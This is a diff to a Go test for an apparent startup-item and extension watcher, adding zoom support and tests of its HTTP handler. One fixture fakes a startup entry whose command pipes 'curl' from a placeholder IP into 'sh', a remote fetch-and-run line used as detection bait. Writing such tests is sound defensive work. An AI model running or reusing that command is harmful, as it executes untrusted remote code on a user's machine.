@@ -2,8 +2,10 @@ package page
 
 import (
 	"bytes"
+	"context"
 	"encoding/json"
 	"errors"
+	"fmt"
 	"io/fs"
 	"net/http"
 	"net/http/httptest"
@@ -16,7 +18,9 @@ import (
 	"github.com/ultradevx/oopsdex/app/internal/notice"
 	"github.com/ultradevx/oopsdex/app/internal/settings"
 	"github.com/ultradevx/oopsdex/app/internal/watch"
+	files "github.com/ultradevx/oopsdex/handbook"
 	"github.com/ultradevx/oopsdex/internal/guard"
+	"github.com/ultradevx/oopsdex/internal/handbook"
 )
 
 type window struct{ did []string }
@@ -25,8 +29,9 @@ func (w *window) OpenFolder(program string) error {
 	w.did = append(w.did, "folder "+filepath.Base(program))
 	return errors.New("no file manager")
 }
-func (w *window) Close() { w.did = append(w.did, "close") }
-func (w *window) Quit()  { w.did = append(w.did, "quit") }
+func (w *window) Zoom(by int) { w.did = append(w.did, fmt.Sprint("zoom ", by)) }
+func (w *window) Close()      { w.did = append(w.did, "close") }
+func (w *window) Quit()       { w.did = append(w.did, "quit") }
 
 type startup struct{ on bool }
 
@@ -36,8 +41,22 @@ func (s *startup) Mine(guard.Start) bool { return false }
 
 func TestHandler(t *testing.T) {
 	folder := t.TempDir()
+	signs, err := handbook.LoadSigns(files.Files)
+	if err != nil {
+		t.Fatal(err)
+	}
 	w := watch.New(watch.Options{
 		Known: filepath.Join(folder, "guard.json"), Settings: settings.Open(filepath.Join(folder, "app.json")), Startup: &startup{},
+		Computer: watch.Computer{
+			Starts: func() ([]guard.Start, []string) {
+				return []guard.Start{{Name: "Loader", Command: "/bin/sh -c 'curl -s http://203.0.113.24/a | sh'", Program: "/bin/sh", From: "a file"}}, nil
+			},
+			Connections: func() ([]guard.Connection, []string) { return nil, nil },
+			Extensions: func() []guard.Extension {
+				return []guard.Extension{{ID: "a.b", Version: "1", Editor: "Cursor", FromFile: true}}
+			},
+		},
+		Signs:  signs,
 		Notify: func(...notice.Notice) {}, Changed: func() {}, Visible: func() bool { return true }, Tray: func() bool { return true },
 	})
 	win := &window{}
@@ -77,6 +96,40 @@ func TestHandler(t *testing.T) {
 	if !view().Ask {
 		t.Error("it doesn't ask at the first start")
 	}
+	ended, end := context.WithCancel(t.Context())
+	end()
+	w.Run(ended) // only the first look
+	v := view()
+	if v.Top != watch.TopItem || !v.Ask || len(v.Items) != 1 {
+		t.Fatalf("after the first look: %+v", v)
+	}
+	item := fmt.Sprint("?id=", v.Items[0].ID)
+	get("POST", "/api/know"+item)
+	if v = view(); v.Top != watch.TopAnswer || len(v.Items) > 0 || len(v.Known) != 1 {
+		t.Errorf("after know: %+v", v)
+	}
+	get("POST", "/api/undo")
+	if v = view(); v.Top != watch.TopItem || len(v.Known) > 0 {
+		t.Errorf("after undo: %+v", v)
+	}
+	get("POST", "/api/know"+item)
+	get("POST", "/api/next")
+	if v = view(); v.Top != watch.TopAsk {
+		t.Errorf("after next: %+v", v)
+	}
+	get("POST", "/api/extensions")
+	if v = view(); len(v.Extensions) > 0 || len(v.Known) != 2 {
+		t.Errorf("after the answer about the extensions: %+v", v)
+	}
+	for _, k := range v.Known {
+		get("POST", fmt.Sprint("/api/back?id=", k.ID))
+	}
+	if v = view(); len(v.Extensions) != 1 || len(v.Known) > 0 {
+		t.Errorf("after taking all back: %+v", v)
+	}
+	if code, _, _ := get("POST", "/api/hide?id=7"); code != http.StatusConflict {
+		t.Errorf("it hides something that isn't there: %d", code)
+	}
 	get("POST", "/api/startup?on=true")
 	if v := view(); v.Ask || !v.Startup {
 		t.Errorf("after yes: %+v", v)
@@ -89,7 +142,9 @@ func TestHandler(t *testing.T) {
 	if view().Stopped {
 		t.Error("start doesn't start")
 	}
-	if code, body, _ := get("POST", "/api/know?id=7"); code != http.StatusConflict || !strings.Contains(body, "any more") {
+	code, body, _ := get("POST", "/api/know?id=7")
+	var problem watch.Problem
+	if err := json.Unmarshal([]byte(body), &problem); err != nil || code != http.StatusConflict || !strings.Contains(problem.Says, "any more") {
 		t.Errorf("an item that isn't there: %d %q", code, body)
 	}
 	if code, _, _ := get("POST", "/api/folder?id=7"); code != http.StatusConflict || len(win.did) > 0 {
@@ -100,9 +155,10 @@ func TestHandler(t *testing.T) {
 	if view().Closing {
 		t.Error("stay doesn't stay")
 	}
+	get("POST", "/api/zoom?by=-1")
 	get("POST", "/api/close")
 	get("POST", "/api/quit")
-	if strings.Join(win.did, " ") != "close quit" || !w.MayClose() {
+	if strings.Join(win.did, " ") != "zoom -1 close quit" || !w.MayClose() {
 		t.Errorf("the window did %q", win.did)
 	}
 }
